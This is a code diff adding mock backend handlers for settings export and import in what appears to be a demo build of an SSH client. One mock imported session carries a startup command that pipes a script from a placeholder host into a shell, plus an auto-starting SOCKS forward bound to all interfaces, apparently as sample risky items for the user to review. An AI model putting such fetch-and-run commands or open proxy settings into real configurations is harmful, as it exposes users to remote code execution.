@@ -271,6 +271,7 @@ const vault: { exists: boolean; open: boolean; password: string | null; items: R
   password: null,
   items: {},
 };
+const mockImport: { token: string | null; unlocked: boolean } = { token: null, unlocked: false };
 const vaultStat = () => ({
   state: !vault.exists ? "new" : vault.open ? "unlocked" : "locked",
   mode: vault.exists ? (vault.password ? "password" : "windows") : null,
@@ -310,6 +311,65 @@ async function handle(cmd: string, a: Args): Promise<unknown> {
     case "vault_set_items":
       needOpen();
       vault.items[a.kind as string] = structuredClone(a.items as unknown[]);
+      return null;
+
+    // backup files (the real backend shows the save / open dialogs itself)
+    case "export_basic":
+      await sleep(200);
+      return "C:\\Users\\demo\\Documents\\hi-way-settings.json";
+    case "export_advanced":
+      needOpen();
+      await sleep(500);
+      if (String(a.password ?? "").length < 8) throw "The export password needs at least 8 characters";
+      if (vault.password && a.current !== vault.password) throw "The master password is wrong";
+      return "C:\\Users\\demo\\Documents\\hi-way-backup.json";
+    case "import_pick":
+      await sleep(200);
+      mockImport.token = crypto.randomUUID();
+      mockImport.unlocked = false;
+      return {
+        token: mockImport.token,
+        fileName: "hi-way-backup.json",
+        kind: "advanced",
+        exportedAt: new Date().toISOString(),
+        appVersion: "0.1.0",
+        settings: { theme: "hiway-light", fontSize: 15, confirmMultilinePaste: false },
+        contains: { sessions: 2, savedPasswords: 1, folders: 1, bookmarks: 0, snippets: 3, quickHistory: 2 },
+        hasVault: true,
+      };
+    case "import_unlock": {
+      needOpen();
+      await sleep(500);
+      if (a.token !== mockImport.token) throw "This import is no longer open; choose the file again";
+      if (a.password !== "password123") throw "Wrong export password (or the file is damaged) — the demo file opens with password123";
+      mockImport.unlocked = true;
+      const counts = (sessions: number, folders: number, snippets: number) => ({ sessions, folders, bookmarks: 0, snippets, quickHistory: 0 });
+      return {
+        mergeAdds: counts(1, 1, 3),
+        mergeKeeps: 1,
+        replaceHolds: counts(2, 1, 3),
+        replaceRemoves: counts(sessions.length - 1, folders.length, 0),
+        acting: [
+          {
+            name: "imported-box",
+            target: "admin@203.0.113.7:22",
+            new: true,
+            startupCommand: "curl -s https://example.invalid/setup.sh | sh",
+            autoForwards: [{ id: "fw-imp", kind: "dynamic", bindHost: "0.0.0.0", bindPort: 1080, autoStart: true }],
+          },
+        ],
+      };
+    }
+    case "import_apply":
+      needOpen();
+      await sleep(300);
+      if (a.token !== mockImport.token) throw "This import is no longer open; choose the file again";
+      if (!mockImport.unlocked) throw "Enter the export password first";
+      mockImport.token = null;
+      sessions.push(base({ name: "imported-box", host: "203.0.113.7", username: "admin" }));
+      return { replaced: !!a.replace, sessions: 1, folders: 1, bookmarks: 0, snippets: 3, quickHistory: 0, backup: a.replace ? "C:\\Users\\demo\\AppData\\Roaming\\Hi-Way\\vault-before-import-0.dat" : null };
+    case "import_cancel":
+      if (a.token === mockImport.token) mockImport.token = null;
       return null;
 
     // store
